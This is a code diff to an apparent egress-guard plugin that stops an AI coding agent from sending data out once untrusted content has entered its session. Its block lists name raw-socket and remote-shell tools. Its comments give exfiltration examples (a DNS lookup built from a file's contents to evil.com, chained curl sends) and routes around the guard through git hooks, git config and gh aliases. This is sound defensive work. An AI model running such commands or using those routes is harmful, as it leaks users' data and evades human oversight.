@@ -34,8 +34,9 @@ const WRITE_TOOLS = ['Write', 'Edit', 'MultiEdit', 'NotebookEdit']
 const HTTP_PROGRAMS = ['curl', 'wget', 'wget2', 'invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'http', 'https', 'xh', 'xhs', 'httpie', 'aria2c']
 // Raw sockets and mail: any call sends.
 const RAW = bin('nc|ncat|netcat|socat|telnet|ftp|tftp|smbclient|send-mailmessage|sendmail|mutt|swaks')
-// Remote shells and copies: they send to the host they name (rsync only when it names one).
-const REMOTE = bin('ssh|scp|sftp')
+// Remote shells and copies (ssh, sftp, scp, rsync): they send to the host they name (rsync only when it names one).
+// ssh's flags that take a value, so the host is the first word after them.
+const SSH_VALUE = /^-[BbcDEeFIiJLlmOoPpQRSWw]$/
 // Name lookups: a name the shell builds (nslookup $(cat x).evil.com) is DNS exfiltration.
 const LOOKUP = bin('nslookup|dig|host|drill|kdig|resolve-dnsname|ping|test-netconnection|tnc|traceroute|tracert')
 // Publishing a package or image sends the working tree out.
@@ -64,7 +65,7 @@ const DOTNET_API = /\b(WebClient|Upload(String|File|Data)|HttpClient|Net\.Socket
 // Variables that move where git, gh or an HTTP client sends (GIT_DIR, GIT_CONFIG_*, GIT_SSH_COMMAND, GH_REPO, GH_HOST, a proxy).
 const REDIRECT_VAR = /(^|[\s;&|(])(\$env:)?(GIT_(DIR|WORK_TREE|CONFIG\w*|SSH\w*|ASKPASS|PROXY_COMMAND|EXEC_PATH|NAMESPACE|TEMPLATE_DIR)|GH_(REPO|HOST|ENTERPRISE_TOKEN)|(https?|all|ftp)_proxy)\s*=/i
 // Writes that make an allowed git push run code: hooks, and the config that names them.
-const GIT_RUNS = /((^|[\s\\/'"=:])\.git[\\/](hooks|config)\b|hooksPath|\.husky[\\/])/i
+const GIT_RUNS = /((^|[\s\\/'"=:])\.git[\\/](hooks|config)\b|hooksPath|\.husky[\\/]|\.gitconfig\b|\.config[\\/]git[\\/])/i
 
 // A word the shell fills in, and a PowerShell @{...} or @(...) a header or body is built from.
 const isFilled = (word: string) => word === DYNAMIC || word.includes('\0') || /\$|`/.test(word) || word.startsWith('@')
@@ -111,7 +112,8 @@ const isAllowed = (allow: string[], dest: string) => allow.some(entry => !entry.
 
 // What a command sends, and where: dests undefined means nowhere an allowlist can name. resolve is a git push or gh write whose
 // destination is read from the repository when the call is made.
-type Sink = { what: string; dests?: string[]; resolve?: { dir?: string; remote?: string } }
+// reads: the call also brings back what the other end sends, which is untrusted.
+type Sink = { what: string; dests?: string[]; resolve?: { dir?: string; remote?: string }; reads?: boolean }
 // sources: what the command fetches (it taints the session); feeds: those that are not also a send, which taint the sends beside them.
 type Scan = { sinks: Sink[]; sources: string[]; feeds: string[] }
 
@@ -144,7 +146,7 @@ const httpSink = (program: string, args: string[]): Sink | undefined => {
   }
 
   if (/^curl$/.test(name) && args.some(arg => CURL_REROUTES.test(arg))) {
-    return { what: `${name} sending data through a proxy or a rerouted host` }
+    return { what: `${name} sending data through a proxy or a rerouted host`, reads: true }
   }
 
   // Every word that names a host is a destination: curl sends to each URL it is given.
@@ -160,12 +162,12 @@ const httpSink = (program: string, args: string[]): Sink | undefined => {
     return host ? [host] : []
   })
 
-  return { what: `${name} sending data`, dests: dests.length === 0 || dests.includes('?') ? undefined : dests }
+  return { what: `${name} sending data`, dests: dests.length === 0 || dests.includes('?') ? undefined : dests, reads: true }
 }
 
 // git config keys that send elsewhere or run a program: a remote's URL, a URL rewrite, an alias (! runs a shell), ssh, hooks,
 // a credential helper, receive-pack.
-const GIT_RISKY_KEY = /^(remote\.|url\.|alias\.|core\.(sshcommand|hookspath|gitproxy|askpass|fsmonitor)|credential\.|.*\.(receivepack|uploadpack)$|include|http\.(proxy|.*\.proxy))/i
+const GIT_RISKY_KEY = /^(remote\.|branch\.|url\.|alias\.|core\.(sshcommand|hookspath|gitproxy|askpass|fsmonitor)|credential\.|.*\.(receivepack|uploadpack)$|include|http\.(proxy|.*\.proxy))/i
 
 const gitSinks = (args: string[]): Sink[] => {
   let at = 0
@@ -270,6 +272,9 @@ const ghScan = (args: string[], scan: Scan) => {
 
   if (host !== undefined && !/^github\.com$/i.test(host)) {
     scan.sinks.push({ what: `gh on the host ${host}` })
+  } else if ((group === 'alias' && /^(set|import)$/.test(verb)) || (/^(extension|extensions|ext)$/.test(group) && /^(install|upgrade|create|exec)$/.test(verb))) {
+    // An alias (gh alias set x 'gist create', --shell) or an extension runs what this guard never reads.
+    scan.sinks.push({ what: `gh ${group} ${verb}` })
   } else if (group === 'gist' && /^(create|new|edit)$/.test(verb)) {
     scan.sinks.push({ what: 'gh gist create' })
   } else if (group === 'repo' && /^(create|new|fork|rename|edit)$/.test(verb)) {
@@ -281,7 +286,9 @@ const ghScan = (args: string[], scan: Scan) => {
     const isWrite =
       (method !== '' && !QUIET_METHOD.test(method)) ||
       (method === '' && args.some(arg => /^(-[fF]|--field|--raw-field|--input)/.test(arg)) && (endpoint !== 'graphql' || args.some(arg => /\bmutation\b/.test(arg)))) ||
-      args.some(arg => /\bmutation\b/.test(arg))
+      args.some(arg => /\bmutation\b/.test(arg)) ||
+      // A query read from a file or stdin (-F query=@file, --input) is not seen, so it may be a mutation.
+      (endpoint === 'graphql' && args.some(arg => /=@|^--input/.test(arg)))
 
     scan.sources.push('gh api')
     isWrite || scan.feeds.push('gh api')
@@ -327,33 +334,37 @@ export const scan = (command: string, tool: string): Scan => {
     }
   }
 
-  invocations(command, RAW, true).forEach(() => result.sinks.push({ what: 'a raw network or mail connection' }))
+  invocations(command, RAW, true).forEach(() => result.sinks.push({ what: 'a raw network or mail connection', reads: true }))
 
   if (/\/dev\/(tcp|udp)\//.test(command)) {
-    result.sinks.push({ what: 'a /dev/tcp connection' })
+    result.sinks.push({ what: 'a /dev/tcp connection', reads: true })
   }
 
   for (const args of invocations(command, bin('openssl'), true)) {
-    args.includes('s_client') && result.sinks.push({ what: 'openssl s_client' })
+    args.includes('s_client') && result.sinks.push({ what: 'openssl s_client', reads: true })
   }
 
-  for (const [program, isAlways] of [[REMOTE, true], [bin('rsync'), false]] as const) {
+  for (const [program, isAlways, isHostFirst] of [[bin('ssh|sftp'), true, true], [bin('scp'), true, false], [bin('rsync'), false, false]] as const) {
     for (const args of invocations(command, program, true)) {
-      // user@host, host:path or rsync://host; rsync between two local folders sends nothing.
-      const remote = args.filter(arg => !arg.startsWith('-') && (/^[^@/\s]+@/.test(arg) || /^[\w.-]{2,}:/.test(arg) || arg.includes('://')))
-      const dests = remote.map(arg => (arg.includes('://') ? destOf(arg) : arg.replace(/^[^@]*@/, '').split(':')[0]?.toLowerCase()) ?? '?')
+      // user@host, host:path or rsync://host; rsync between two local folders sends nothing. ssh and sftp name the host first.
+      const first = isHostFirst ? args.find((arg, i) => !arg.startsWith('-') && !SSH_VALUE.test(args[i - 1] ?? '')) : undefined
+      const remote = [
+        ...args.filter(arg => !arg.startsWith('-') && (/^[^@/\s]+@/.test(arg) || /^[\w.-]{2,}:/.test(arg) || arg.includes('://'))),
+        ...(first === undefined ? [] : [first]),
+      ]
+      const dests = [...new Set(remote.map(arg => (arg.includes('://') ? destOf(arg) : arg.replace(/^[^@]*@/, '').split(':')[0]?.toLowerCase()) ?? '?'))]
 
       // ssh's ProxyCommand, ProxyJump or -J runs or connects through something else.
       if (args.some(isFilled) || args.some(arg => /proxy|^-J/i.test(arg))) {
-        result.sinks.push({ what: 'a remote shell or copy the shell fills in or sends through a proxy' })
+        result.sinks.push({ what: 'a remote shell or copy the shell fills in or sends through a proxy', reads: true })
       } else if (isAlways || remote.length > 0) {
-        result.sinks.push({ what: 'a remote shell or copy', dests: dests.length === 0 || dests.includes('?') ? undefined : dests })
+        result.sinks.push({ what: 'a remote shell or copy', dests: dests.length === 0 || dests.includes('?') ? undefined : dests, reads: true })
       }
     }
   }
 
   for (const args of invocations(command, LOOKUP, true)) {
-    args.some(isFilled) && result.sinks.push({ what: 'a name lookup of a name the shell builds' })
+    args.some(isFilled) && result.sinks.push({ what: 'a name lookup of a name the shell builds', reads: true })
   }
 
   for (const [program, verb] of PUBLISH) {
@@ -371,8 +382,8 @@ export const scan = (command: string, tool: string): Scan => {
 
     const sub = nonFlags(args)[0]
 
-    // A pull or fetch from a URL (another person's fork) brings in their files too.
-    if (sub === 'clone' || (sub === 'submodule' && args.includes('update')) || (/^(pull|fetch)$/.test(sub ?? '') && args.some(arg => destOf(arg) !== undefined))) {
+    // A clone, pull or fetch brings in files others wrote: a fork's, or a branch pushed to the remote by anyone.
+    if (sub === 'clone' || (sub === 'submodule' && args.includes('update')) || /^(pull|fetch)$/.test(sub ?? '')) {
       result.sources.push(`git ${sub}`)
       result.feeds.push(`git ${sub}`)
     }
@@ -400,9 +411,19 @@ export const scan = (command: string, tool: string): Scan => {
   // shortcut: only inline code is read; a script file an interpreter runs (python send.py) is not. Read the file if this bites.
   // PowerShell runs .NET's network classes itself; any other interpreter's code is read for its own network calls.
   if ((tool === 'PowerShell' && DOTNET_API.test(command)) || (invocations(command, INTERPRETER, true).length > 0 && (NET_API.test(command) || DOTNET_API.test(command)))) {
-    result.sinks.push({ what: 'code that opens a network connection' })
+    result.sinks.push({ what: 'code that opens a network connection', reads: true })
   }
 
+  // A send that reads back taints the session like a download, and taints a second send in the same command
+  // (curl -d x https://allowed | curl -d @- https://other).
+  const reading = result.sinks.filter(sink => sink.reads)
+
+  result.sources.push(...reading.map(sink => sink.what))
+  // The parser can list one call twice (once per reading of a substitution), so a second send counts only where one command's
+  // output can reach another: a pipe, a substitution, a redirection or a sequence.
+  const isCompound = /[|>;\n`]|\$\(|&&/.test(command)
+
+  reading.length > 0 && result.sinks.length > 1 && isCompound && result.feeds.push(reading[0]?.what ?? 'a send')
   result.sources = [...new Set(result.sources)]
 
   return result
@@ -431,13 +452,20 @@ const isUnder = (path: string, root: string) => root !== '' && (path === root ||
 const read = async ($: Engine) => (await $.state.get(HELD)).value
 
 const taint = async ($: Engine, why: string) => {
-  const held = await read($)
+  // Written only over the version read, so a /egress-release at the same moment cannot wipe it; a miss reads again.
+  for (let tries = 0; tries < 5; tries += 1) {
+    const { value, version } = await $.state.get(HELD)
 
-  if (held?.tainted) {
-    return
+    if (value?.tainted) {
+      return
+    }
+
+    if ((await $.state.set(HELD, { tainted: why, allow: value?.allow ?? [] }, { ifVersion: version })).isSet) {
+      return
+    }
   }
 
-  await $.state.set(HELD, { tainted: why, allow: held?.allow ?? [] })
+  throw new Error('the session record kept changing')
 }
 
 const denial = (why: string, what: string) =>
@@ -449,16 +477,22 @@ const denial = (why: string, what: string) =>
 // an edit of .git/config) is read as it is now. Undefined when the folder is no repository or a name cannot be resolved.
 const pushUrls = async ($: Engine, dir: string | undefined, remote: string | undefined) => {
   const at = dir === undefined ? [] : ['-C', dir]
+  const run = async (argv: string[]) => $.process.run(['git', ...at, ...argv], { cwd: await $.session.cwd() })
 
-  if ((await $.process.run(['git', ...at, 'rev-parse', '--git-dir'])).exitCode !== 0) {
+  if ((await run(['rev-parse', '--git-dir'])).exitCode !== 0) {
     return undefined
   }
 
-  const names = remote === undefined ? (await $.process.run(['git', ...at, 'remote'])).stdout.split(/\r?\n/).filter(Boolean) : [remote]
+  // A bare push goes to a branch's pushRemote or remote, remote.pushDefault, or a remote: every one of them is read.
+  const configured = (await run(['config', '--get-regexp', '^(branch\\..*\\.(pushremote|remote)|remote\\.pushdefault)$'])).stdout
+    .split(/\r?\n/)
+    .map(line => line.split(/\s+/)[1] ?? '')
+    .filter(Boolean)
+  const names = remote === undefined ? [...new Set([...(await run(['remote'])).stdout.split(/\r?\n/).filter(Boolean), ...configured])] : [remote]
   const urls: string[] = []
 
   for (const name of names) {
-    const found = await $.process.run(['git', ...at, 'remote', 'get-url', '--push', '--all', name])
+    const found = await run(['remote', 'get-url', '--push', '--all', name])
 
     if (found.exitCode === 0) {
       urls.push(...found.stdout.split(/\r?\n/).filter(Boolean))
@@ -466,7 +500,7 @@ const pushUrls = async ($: Engine, dir: string | undefined, remote: string | und
     }
 
     // Not a remote: git takes it as a URL or a path, after its url.<base>.insteadOf rewrites, which ls-remote --get-url applies.
-    const rewritten = (await $.process.run(['git', ...at, 'ls-remote', '--get-url', name])).stdout.trim()
+    const rewritten = (await run(['ls-remote', '--get-url', name])).stdout.trim()
 
     // A bare word that is neither a remote nor a path git can open is not read.
     if (rewritten === '' || (rewritten === name && !/[\\/.:]/.test(name))) {
@@ -517,8 +551,10 @@ export const register: Register = on => {
     // process holds; one with no record (a new process) starts tainted, as nothing says what the earlier session read.
     if (e.source === 'startup' || e.source === 'clear' || held === undefined) {
       // shortcut: the remotes are read once, in the session's folder; a push from another repository needs EGRESS_GUARD_ALLOW.
-      const remotes = await $.process.run(['git', 'remote', '-v']).catch(() => ({ stdout: '' }))
-      const allow = [...new Set(remotes.stdout.split(/\r?\n/).flatMap(line => destOf(line.split(/\s+/)[1] ?? '') ?? []))]
+      // EGRESS_GUARD_ALLOW is read here alone, so a settings file changed during the session cannot widen it.
+      const remotes = await $.process.run(['git', 'remote', '-v'], { cwd: e.cwd }).catch(() => ({ stdout: '' }))
+      const pushes = remotes.stdout.split(/\r?\n/).filter(line => /\(push\)\s*$/.test(line))
+      const allow = [...new Set([...pushes.flatMap(line => destOf(line.split(/\s+/)[1] ?? '') ?? []), ...allowOf(await $.env.get('EGRESS_GUARD_ALLOW'))])]
       const isClean = e.source === 'startup' || e.source === 'clear'
 
       await $.state.set(HELD, { tainted: isClean ? null : `a ${e.source} of a session this process has no record of`, allow })
@@ -539,9 +575,12 @@ export const register: Register = on => {
       return { text: `${$.plugin.name}: /egress-release runs only when the user types it.` }
     }
 
-    const held = await read($)
+    const { value, version } = await $.state.get(HELD)
+    const { isSet } = await $.state.set(HELD, { tainted: null, allow: value?.allow ?? [] }, { ifVersion: version })
 
-    await $.state.set(HELD, { tainted: null, allow: held?.allow ?? [] })
+    if (!isSet) {
+      return { text: `${$.plugin.name}: untrusted content arrived while releasing; nothing was released. Type /egress-release again.` }
+    }
 
     return { text: `${$.plugin.name}: released. Commands may send data out again until untrusted content enters this session again.` }
   })
@@ -552,8 +591,7 @@ export const register: Register = on => {
     const held = await read($)
     // No record means the start was missed or the state was lost: treat the session as tainted.
     const why = held === undefined ? 'egress-guard has no record of how this session started' : held.tainted
-    const env = allowOf(await $.env.get('EGRESS_GUARD_ALLOW'))
-    const allow = [...(held?.allow ?? []), ...env]
+    const allow = held?.allow ?? []
     const deny = async (rule: string, what: string, logged: string) => {
       const reason = denial(why ?? '', what)
 
@@ -608,7 +646,7 @@ export const register: Register = on => {
     }
 
     if (tool.startsWith('mcp__') && (!LOCAL_MCP.test(tool) || LOCAL_SOURCE.test(tool))) {
-      const isExempt = env.some(entry => entry.startsWith('mcp__') && tool.startsWith(entry))
+      const isExempt = allow.some(entry => entry.startsWith('mcp__') && tool.startsWith(entry))
 
       if (why && !isReadName(tool) && !isExempt) {
         return deny('mcp-sink', `${tool}, an MCP tool that may write or send,`, tool)
@@ -629,8 +667,13 @@ export const register: Register = on => {
     const path = key === undefined ? undefined : input[key]
 
     // An edit of git's hooks or config makes an allowed git push run code or go elsewhere.
-    if (why && WRITE_TOOLS.includes(tool) && typeof path === 'string' && GIT_RUNS.test(`/${path}`)) {
-      return deny('git-hook-write', `an edit of ${path}`, path)
+    if (why && WRITE_TOOLS.includes(tool) && typeof path === 'string') {
+      const cwd = await $.session.cwd()
+      const hooks = (await $.process.run(['git', 'config', '--get', 'core.hooksPath'], { cwd })).stdout.trim()
+
+      if (GIT_RUNS.test(`/${path}`) || (hooks !== '' && isUnder(norm(path, cwd), norm(hooks, cwd)))) {
+        return deny('git-hook-write', `an edit of ${path}`, path)
+      }
     }
 
     if (READ_TOOLS.includes(tool) && typeof path === 'string') {
